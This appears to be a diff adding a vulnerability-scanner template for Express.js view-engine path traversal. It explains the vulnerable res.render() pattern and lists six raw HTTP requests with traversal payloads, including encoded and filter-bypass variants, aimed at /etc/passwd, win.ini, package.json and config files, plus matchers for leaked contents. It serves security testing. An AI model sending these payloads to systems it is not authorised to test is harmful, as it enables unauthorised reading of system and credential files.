@@ -1,0 +1,103 @@
+id: express-path-traversal-view-engine
+
+info:
+  name: Express.js View Engine Path Traversal
+  author: security-researcher
+  severity: high
+  description: |
+    Express.js view engine (lib/view.js:104-123) uses path.resolve() for template
+    lookup, which could potentially be exploited if view names are user-controlled.
+
+    Vulnerable code pattern:
+    app.get('/page', (req, res) => {
+      res.render(req.query.template);  // DANGEROUS!
+    });
+
+    If an attacker controls the view name, they might be able to:
+    1. Read arbitrary files outside the views directory
+    2. Access sensitive configuration files
+    3. Include templates from unexpected locations
+    4. Bypass view directory restrictions
+
+    Example attack:
+    GET /page?template=../../../../etc/passwd
+    GET /page?template=../../../config/database
+
+    While Express uses path.resolve(), improper configuration of view directories
+    or direct user input in render() calls can lead to path traversal.
+  reference:
+    - https://github.com/expressjs/express/blob/master/lib/view.js#L104-123
+    - https://owasp.org/www-community/attacks/Path_Traversal
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 7.5
+    cwe-id: CWE-22
+  metadata:
+    max-request: 6
+  tags: express,path-traversal,lfi,template,misconfig
+
+http:
+  - raw:
+      - |
+        GET /?view=../../../../etc/passwd HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0
+
+      - |
+        GET /page?template=../../config/database HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0
+
+      - |
+        GET /render?page=../../../package.json HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0
+
+      - |
+        GET /view?name=....//....//....//etc/passwd HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0
+
+      - |
+        GET /?template=..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0
+
+      - |
+        GET /render?view=..\\..\\..\\..\\windows\\win.ini HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0
+
+    matchers-condition: or
+    matchers:
+      - type: regex
+        part: body
+        regex:
+          - "root:[x*]:0:0:"
+          - "\\[extensions\\]"
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - '"name":'
+          - '"version":'
+          - '"dependencies":'
+        condition: and
+
+      - type: word
+        part: body
+        words:
+          - "Error: Failed to lookup view"
+          - "ENOENT"
+          - "/etc/passwd"
+          - "package.json"
+        condition: and
+
+    extractors:
+      - type: regex
+        part: body
+        group: 1
+        regex:
+          - 'Failed to lookup view "([^"]+)"'
+          - 'ENOENT.*?([/\\\\][^\\s]+)'
